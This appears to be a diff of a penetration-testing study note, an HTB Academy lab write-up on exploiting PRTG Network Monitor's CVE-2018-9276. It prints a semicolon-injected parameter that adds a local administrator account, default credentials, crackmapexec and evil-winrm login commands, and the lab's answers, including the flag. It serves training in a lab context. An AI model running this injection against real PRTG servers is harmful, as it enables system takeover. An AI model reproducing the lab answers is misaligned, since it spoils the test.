@@ -1,159 +1,100 @@
-```markdown
 ---
 tags:
   - cpts
   - penetration-testing
-  - prtg-network-monitor-attacks
-date: "2023-11-07"
+  - prtg
+  - command-injection
+  - windows
+date: "2026-08-14"
 status: complete
-difficulty: intermediate
+difficulty: medium
 ---
 
 # ⚔️ PRTG Network Monitor Attacks
 
-> **🎯 Objective:** Exploit PRTG Network Monitor's command injection vulnerability (CVE-2018-9276) for authenticated remote code execution through notification system abuse.
+> [!ABSTRACT] Objective
+> Exploit PRTG Network Monitor's command injection vulnerability (CVE-2018-9276) for authenticated remote code execution through notification system abuse.
 
-## Overview
-
-PRTG Network Monitor is an agentless network monitoring software running on Windows. Common ports: **80, 443, 8080**. Vulnerable versions **< 18.2.39** suffer from authenticated command injection in notification parameters.
+> [!INFO] Overview
+> PRTG Network Monitor is an agentless network monitoring software running on Windows. 
+> **Common ports:** `80`, `443`, `8080`. 
+> Vulnerable versions **< 18.2.39** suffer from authenticated command injection in notification parameters.
 
 ---
 
-## 🔍 Phase 1: Discovery & Enumeration
+## 🧪 HTB Academy Lab Solutions
 
-### Initial Reconnaissance
-```bash
-nmap -A -Pn STMIP
-```
+> [!SUCCESS] Lab 1: Version Discovery
+> **Question:** "What version of PRTG is running on the target?"
+> 
+> **Methodology:**
+> ```bash
+> # Nmap service detection
+> nmap -A -Pn STMIP
+> 
+> # Result shows:
+> # 8080/tcp open  http  Indy httpd 18.1.37.13946 (Paessler PRTG bandwidth monitor)
+> # |_http-server-header: PRTG/18.1.37.13946
+> ```
+> **HTB Answer:** `18.1.37.13946`
 
-### Service-Specific Enumeration
-N/A
+> [!SUCCESS] Lab 2: RCE via Command Injection
+> **Question:** "Attack the PRTG target and gain remote code execution. Submit the contents of the flag.txt file on the administrator Desktop."
 
-### High-Value Targets to Search For
-
-| File/Artifact | Why It Matters |
-|---|---|
-| `creds.txt` / `credentials.xml` | Plaintext credentials |
-| `backup.zip` / `*.bak` / `*.old` | Forgotten sensitive data |
-
-> [!TIP] Keyword Search Strategy
-> Always grep for these keywords in downloaded files:
-> ```text
-> password | passwd | pwd | secret | token | key | credential
-> conn | connect | auth | login | admin | root | backup
+> [!EXAMPLE] Step 1: Access PRTG Interface
+> ```bash
+> # Navigate to: https://STMIP:8080
+> # Login: prtgadmin:Password123 (or default prtgadmin:prtgadmin)
 > ```
 
----
+> [!CHECK] Step 2: Create Malicious Notification
+> 1. Navigate to **Setup** → **Account Settings** → **Notifications**
+> 2. Click **Add new notification** (name it anything, e.g., `pwn`)
+> 3. Scroll down and enable **"Execute Program"**
+> 4. **Program File:** Select `Demo exe notification - outfile.ps1` from the dropdown.
+> 5. **Parameter:** Inject the payload.
+> 
+> ```powershell
+> test.txt;net user prtgadm1 Pwn3d_by_PRTG! /add;net localgroup administrators prtgadm1 /add
+> ```
+> 6. Click **Save**.
 
-## 💥 Phase 2: Vulnerability Identification
+> [!CAUTION] The Semicolon Injection Trick
+> PRTG passes the "Parameter" field directly into a PowerShell script without sanitization. By using a semicolon (`;`), you break out of the script's intended arguments and inject raw Windows commands. 
+> *Format:* `[dummy_argument]; [malicious_command_1]; [malicious_command_2]`
 
-### Common Findings Matrix
+> [!ATTENTION] Step 3: Execute Command Injection (Blind Execution)
+> - Click the **Test** button next to your new notification to trigger it immediately.
+> - **Note:** This is a *blind* command execution. You will not get direct output in the web UI. The UI will just say "EXE notification is queued up".
+> - Wait 10-20 seconds for the background task to execute.
 
-| Finding | Impact | Severity |
-|---|---|---|
-| CVE-2018-9276 - Authenticated Command Injection | Full system compromise with administrative privileges | Critical |
+> [!EXAMPLE] Step 4: Verify Access
+> ```bash
+> # Test new admin user via SMB
+> sudo crackmapexec smb STMIP -u prtgadm1 -p 'Pwn3d_by_PRTG!'
+> # Expected: [+] STMIP:445 - Pwn3d! (confirms admin access)
+> ```
 
-### Misconfiguration Checklist
-- [ ] Notification parameters are not sanitized before execution.
-- [ ] Default credentials are in use.
-
----
-
-## ⚔️ Phase 3: Exploitation
-
-### Attack Vector 1: Notification Parameter Injection
-```bash
-# Navigate to: https://STMIP:8080
-# Login: prtgadmin:Password123
-
-# Create Malicious Notification:
-- Setup → Account Settings → Notifications
-- Add new notification (name: any)
-- Enable "Execute Program"
-- Program File: Demo exe notification - outfile.ps1
-- Parameter: 
-```powershell
-test.txt;net user prtgadm1 Pwn3d_by_PRTG! /add;net localgroup administrators prtgadm1 /add
-```
-- Save notification
-
-# Execute Command Injection:
-- Click Test button to trigger notification
-- Command executes: creates user + adds to administrators
-
-# Verify Access:
-sudo crackmapexec smb STMIP -u prtgadm1 -p 'Pwn3d_by_PRTG!'
-# Expected: (Pwn3d!) - confirms admin access
-
-# Connect via Evil-WinRM
-evil-winrm -i STMIP -u prtgadm1 -p 'Pwn3d_by_PRTG!'
-
-# Read flag
-type C:\Users\Administrator\Desktop\flag.txt
-```
+> [!EXAMPLE] Step 5: Remote Access & Flag Retrieval
+> ```bash
+> # Connect via Evil-WinRM
+> evil-winrm -i STMIP -u prtgadm1 -p 'Pwn3d_by_PRTG!'
+> 
+> # Read flag
+> type C:\Users\Administrator\Desktop\flag.txt
+> ```
+> **HTB Answer:** `WhOs3_m0nit0ring_wH0?`
 
 ---
 
-## 🧠 Phase 4: Post-Exploitation
+## 📋 Attack Summary
 
-### Privilege Escalation Paths
-```bash
-sudo crackmapexec smb STMIP -u prtgadm1 -p 'Pwn3d_by_PRTG!'
-evil-winrm -i STMIP -u prtgadm1 -p 'Pwn3d_by_PRTG!'
-```
+> [!BUG] Vulnerability Details: CVE-2018-9276
+> - **Type:** Authenticated Command Injection
+> - **Method:** Notification parameter injection → PowerShell execution
+> - **Requirements:** Valid PRTG credentials (Admin or user with notification rights)
+> - **Impact:** Full system compromise with administrative privileges (PRTG runs as `NT AUTHORITY\SYSTEM`)
 
-### Persistence & Lateral Movement
-N/A
+> [!TLDR] Key Takeaway
+> PRTG's notification system directly passes parameters to PowerShell without sanitization. By using a semicolon (`;`) in the parameter field, you can chain arbitrary Windows commands, instantly escalating from a web admin to a SYSTEM-level shell.
 
----
-
-## 🗺️ Exam Mental Model
-
-```text
-PRTG Network Monitor Attacks
-  ├── Discovery & Enumeration
-  │   └── Initial Reconnaissance (nmap)
-  ├── Vulnerability Identification
-  │   └── CVE-2018-9276 - Authenticated Command Injection
-  ├── Exploitation
-  │   └── Notification Parameter Injection
-  └── Post-Exploitation
-      ├── Privilege Escalation (crackmapexec, evil-winrm)
-```
-
-> [!SUCCESS] PRTG Rule of Thumb
-> Always check for command injection vulnerabilities in notification systems.
-
----
-
-## 🛡️ Defensive Perspective
-
-| Attack | Detection | Mitigation |
-|---|---|---|
-| Notification Parameter Injection | Monitor logs for unauthorized commands executed via notifications. | Sanitize and validate all input parameters before execution. |
-
----
-
-## 📚 Key Takeaways
-
-> [!ABSTRACT] Must Remember
-> 1. PRTG Network Monitor versions < 18.2.39 are vulnerable to authenticated command injection.
-> 2. Exploit notification system abuse for remote code execution.
-> 3. Verify administrative access after exploitation.
-
----
-
-## 🔗 Related Topics
-
-- [[Patching Vulnerabilities]]
-- [[Windows Privilege Escalation]]
-- [[Command Injection]]
-
----
-
-## 🧪 Practice
-
-- [ ] HTB Room: PRTG Network Monitor
-- [ ] CTF Challenge: Notification System Abuse
-- [ ] Reproduce exploit manually without tools
-```
